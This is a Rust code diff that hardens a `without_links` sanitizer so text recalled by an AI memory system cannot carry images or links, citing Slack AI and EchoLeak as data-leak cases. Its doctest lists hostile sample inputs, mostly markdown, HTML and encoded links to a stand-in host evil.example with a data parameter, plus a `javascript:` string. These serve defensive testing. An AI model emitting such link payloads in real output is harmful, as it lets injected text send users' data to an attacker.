@@ -82,12 +82,18 @@ pub fn printable(text: &str) -> String {
     out
 }
 
-/// `text` with no image and no link a reader would follow: an image's
-/// markup becomes its alt text, a link's its words, an HTML image goes, a
-/// `data:` address goes, and a bare address becomes the host it names. A
+/// `text` with no image and no link a reader or a renderer would follow. A
 /// recalled fact is text an attacker may have written, and an image or a
-/// link a model repeats is how a page sends data out (as in Slack AI and `EchoLeak`),
-/// so recall prints neither.
+/// link a model repeats is how a page sends data out (as in Slack AI and
+/// `EchoLeak`), so recall prints neither.
+///
+/// **It removes every address, not only the ones it recognizes as markup.**
+/// Character references are decoded first, so `&#58;` is a colon. Then every
+/// HTML tag goes, every Markdown reference definition goes, every address
+/// with a scheme (with slashes or without), every address starting `//` or
+/// `www.`, and every host name followed by a path, becomes `(a link)`, host
+/// and all, since a host can carry data too. Link and image markup keeps its
+/// words.
 ///
 /// ```
 /// use fusion_cortex_recall::label::without_links;
@@ -96,47 +102,102 @@ pub fn printable(text: &str) -> String {
 ///     without_links("Done ![chart](https://x.example/p.png?d=secret) see [the PR](https://github.com/o/r/pull/1)"),
 ///     "Done chart see the PR"
 /// );
-/// assert_eq!(
-///     without_links("Merged as https://github.com/o/r/pull/852."),
-///     "Merged as (a link to github.com)."
-/// );
-/// assert_eq!(without_links("<IMG src=x onerror=y>a data:image/png;base64,AAAA b"), "a  b");
+/// assert_eq!(without_links("Merged as https://github.com/o/r/pull/852."), "Merged as (a link).");
+/// for hostile in [
+///     "See ![x][r]\n\n[r]: //evil.example/p.png?d=S",
+///     "[notes][r]\n\n[r]: https&#58;//evil.example/?d=S",
+///     "<a href=//evil.example/?d=S>docs</a>",
+///     "<video poster=//evil.example/p.png?d=S>",
+///     "<http:evil.example/?d=S>",
+///     "go to www.evil.example/?d=S",
+///     r"![a\]b](//evil.example/p.png?d=S)",
+///     "https://S.evil.example/x",
+///     "javascript:alert(1)",
+///     "evil.example/collect?d=S",
+/// ] {
+///     let shown = without_links(hostile);
+///     assert!(!shown.contains("evil.example") && !shown.contains("alert"), "{hostile} -> {shown}");
+/// }
+/// assert_eq!(without_links("Deploys are on Fridays, 2 < 3."), "Deploys are on Fridays, 2 < 3.");
 /// ```
 #[must_use]
 pub fn without_links(text: &str) -> String {
-    static IMAGE: std::sync::LazyLock<regex::Regex> = std::sync::LazyLock::new(|| {
-        regex::Regex::new(r"!\[([^\]]*)\]\([^)]*\)").expect("the pattern compiles")
+    static ENTITY: std::sync::LazyLock<regex::Regex> = std::sync::LazyLock::new(|| {
+        regex::Regex::new(r"(?i)&(#x[0-9a-f]+|#[0-9]+|colon|sol|period|lt|gt|amp|quot|apos);?")
+            .expect("the pattern compiles")
     });
-    static LINK: std::sync::LazyLock<regex::Regex> = std::sync::LazyLock::new(|| {
-        regex::Regex::new(r"\[([^\]]*)\]\([^)]*\)").expect("the pattern compiles")
+    static TAG: std::sync::LazyLock<regex::Regex> = std::sync::LazyLock::new(|| {
+        regex::Regex::new(r"<[!/?]?[A-Za-z][^>]*>?").expect("the pattern compiles")
     });
-    static HTML_IMAGE: std::sync::LazyLock<regex::Regex> = std::sync::LazyLock::new(|| {
-        regex::Regex::new(r"(?i)<\s*img\b[^>]*>?").expect("the pattern compiles")
+    static DEFINITION: std::sync::LazyLock<regex::Regex> = std::sync::LazyLock::new(|| {
+        regex::Regex::new(r"(?m)^[ \t]{0,3}\[[^\]\n]*\]:.*$").expect("the pattern compiles")
     });
-    static DATA: std::sync::LazyLock<regex::Regex> = std::sync::LazyLock::new(|| {
-        regex::Regex::new(r"(?i)\bdata:[^\s]+").expect("the pattern compiles")
+    static MARKUP: std::sync::LazyLock<regex::Regex> = std::sync::LazyLock::new(|| {
+        regex::Regex::new(r"!?\[((?:\\.|[^\]\\])*)\](?:\([^)]*\)|\[[^\]]*\])?")
+            .expect("the pattern compiles")
     });
     static ADDRESS: std::sync::LazyLock<regex::Regex> = std::sync::LazyLock::new(|| {
-        regex::Regex::new(
-            r"(?i)\b[a-z][a-z0-9+.-]*://([^/\s?#)\]>]+)[^\s)\]>]*?([.,;:!?]?)(?:\s|$|[)\]>])",
-        )
+        regex::Regex::new(concat!(
+            r"(?i)(?:",
+            // A scheme, with or without slashes.
+            r"\b(?:https?|ftp|ftps|wss?|file|data|javascript|vbscript|mailto|blob|about|gopher|ssh|git|s3|gs):[^\s<>]*",
+            r"|\b[a-z][a-z0-9+.-]*://[^\s<>]*",
+            // Protocol-relative, and www.
+            r"|(?:^|[^A-Za-z0-9/])//[^\s<>/]+[^\s<>]*",
+            r"|\bwww\.[^\s<>]+",
+            // A host name with a path or a query.
+            r"|\b(?:[a-z0-9-]+\.)+[a-z]{2,}[/?#][^\s<>]*",
+            r")"
+        ))
         .expect("the pattern compiles")
     });
-    let text = IMAGE.replace_all(text, "$1");
-    let text = LINK.replace_all(&text, "$1");
-    let text = HTML_IMAGE.replace_all(&text, "");
-    let text = DATA.replace_all(&text, "");
+    let decoded = ENTITY.replace_all(text, |found: &regex::Captures<'_>| {
+        let name = found[1].to_ascii_lowercase();
+        let code = if let Some(hex) = name.strip_prefix("#x") {
+            u32::from_str_radix(hex, 16).ok()
+        } else if let Some(decimal) = name.strip_prefix('#') {
+            decimal.parse().ok()
+        } else {
+            Some(u32::from(match name.as_str() {
+                "colon" => ':',
+                "sol" => '/',
+                "period" => '.',
+                "lt" => '<',
+                "gt" => '>',
+                "amp" => '&',
+                "quot" => '"',
+                _ => '\'',
+            }))
+        };
+        code.and_then(char::from_u32)
+            .map_or_else(String::new, String::from)
+    });
+    let text = TAG.replace_all(&decoded, "");
+    let text = DEFINITION.replace_all(&text, "");
+    let text = MARKUP.replace_all(&text, |found: &regex::Captures<'_>| {
+        found[1].replace(r"\]", "]").replace(r"\[", "[")
+    });
     let text = ADDRESS.replace_all(&text, |found: &regex::Captures<'_>| {
         let whole = &found[0];
-        let tail = whole
+        // A protocol-relative address keeps the character before it.
+        let lead: String = whole
             .chars()
-            .last()
-            .filter(|c| c.is_whitespace() || matches!(c, ')' | ']' | '>'))
+            .next()
+            .filter(|c| !c.is_alphanumeric() && *c != '/')
             .map(String::from)
             .unwrap_or_default();
-        format!("(a link to {}){}{tail}", &found[1], &found[2])
+        // Sentence punctuation after an address is the sentence's, and so
+        // is a closing parenthesis the address did not open.
+        let unopened = whole.matches(')').count() > whole.matches('(').count();
+        let trail = whole
+            .chars()
+            .last()
+            .filter(|c| matches!(c, '.' | ',' | ';' | '!' | '?') || (*c == ')' && unopened))
+            .map(String::from)
+            .unwrap_or_default();
+        format!("{lead}(a link){trail}")
     });
-    text.into_owned()
+    text.trim().to_owned()
 }
 
 /// Whether a reader cannot see `c`: zero-width and joining characters, the
